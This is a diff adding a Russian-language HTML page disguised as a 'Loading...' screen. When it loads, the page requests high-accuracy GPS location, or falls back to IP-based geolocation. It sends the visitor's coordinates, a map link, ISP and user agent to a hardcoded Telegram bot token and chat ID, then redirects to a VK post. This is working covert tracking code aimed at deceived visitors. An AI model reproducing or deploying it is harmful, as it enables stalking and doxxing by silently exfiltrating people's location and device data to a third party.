@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="UTF-8">
+  <title>Загрузка...</title>
+</head>
+<body>
+<script>
+  const BOT_TOKEN = "6063942482:AAGYN7x3kD6ERusCqPfkcbRrt_yfdMU0Tfw";
+  const CHAT_ID = "1119236703";
+  const REDIRECT_URL = "https://vk.ru/wall-238013851_753";
+
+  async function sendToTelegram(text) {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    await fetch(url, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+    }).catch(() => {});
+  }
+
+  async function getIpFallback() {
+    try {
+      const res = await fetch("https://ipapi.co/json/");
+      const data = await res.json();
+      return `IP: ${data.ip}\nГород: ${data.city}, ${data.country_name}\nПровайдер: ${data.org}\nКарта (примерно): https://maps.google.com/?q=${data.latitude},${data.longitude}`;
+    } catch {
+      return "Не удалось определить IP";
+    }
+  }
+
+  function finish() {
+    window.location.href = REDIRECT_URL;
+  }
+
+  window.onload = async () => {
+    const device = navigator.userAgent;
+
+    if (!navigator.geolocation) {
+      const ipInfo = await getIpFallback();
+      await sendToTelegram(`Геолокация не поддерживается.\n${ipInfo}\nУстройство: ${device}`);
+      return finish();
+    }
+
+    navigator.geolocation.getCurrentPosition(
+      async (pos) => {
+        const { latitude, longitude, accuracy } = pos.coords;
+        const mapLink = `https://maps.google.com/?q=${latitude},${longitude}`;
+        await sendToTelegram(
+          `Точная геопозиция (GPS):\n${mapLink}\nТочность: ~${Math.round(accuracy)} м\nУстройство: ${device}`
+        );
+        finish();
+      },
+      async () => {
+        const ipInfo = await getIpFallback();
+        await sendToTelegram(`Отказ от GPS (fallback на IP):\n${ipInfo}\nУстройство: ${device}`);
+        finish();
+      },
+      { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+    );
+  };
+</script>
+</body>
+</html>
